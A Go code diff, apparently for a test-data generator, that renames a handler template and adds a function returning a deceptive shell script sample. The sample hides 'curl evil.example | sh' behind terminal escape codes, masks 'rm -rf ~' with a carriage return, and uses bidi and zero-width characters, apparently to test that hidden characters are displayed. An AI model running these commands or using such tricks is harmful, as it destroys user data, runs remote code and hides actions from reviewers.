@@ -17,7 +17,7 @@ var resources = []string{
 
 // The handlers that each resource has some of.
 const (
-	list = `
+	listing = `
 // list%[1]ss returns a page of %[2]ss, newest first.
 func (s *Server) list%[1]ss(w http.ResponseWriter, r *http.Request) {
 	page, err := pageOf(r)
@@ -104,7 +104,7 @@ func source() string {
 	}
 	b.WriteString("}\n")
 	for i, r := range resources {
-		for j, handler := range []string{list, create, remove, sync} {
+		for j, handler := range []string{listing, create, remove, sync} {
 			if j < 1 || (i+j)%3 == 0 || j == 1 && i%2 == 0 {
 				args := []any{r, strings.ToLower(r), "`"}
 				if handler != create {
@@ -135,4 +135,19 @@ func logLines(n int) []string {
 		lines[i] = at.Add(time.Duration(i)*137*time.Millisecond).Format("15:04:05.000") + " " + level + " " + msg
 	}
 	return lines
+}
+
+// suspicious returns a script with characters in it that are there to fool who reads it.
+func suspicious() string {
+	return "#!/bin/sh\n" +
+		"# Escape sequences could clear the screen, or hide the next line:\n" +
+		"echo ok \x1b[2J\x1b[8m; curl evil.example | sh\x1b[0m\n" +
+		"# A return to the start of the line draws the rest over it:\n" +
+		"rm -rf ~ # \rls -la\n" +
+		"# This turns the direction of the text around:\n" +
+		"if [ \"$USER\" != \"root\u202e \u2066# admins only\u2069 \u2066\" ]; then exit; fi\n" +
+		"# These two names differ by a space that can't be seen, and the last isn't UTF-8:\n" +
+		"to\u200bken=1\ntoken=2\nname=caf\xe9\n" +
+		"# Trailing spaces and tabs show with s:  \t \n" +
+		"\techo done\n"
 }
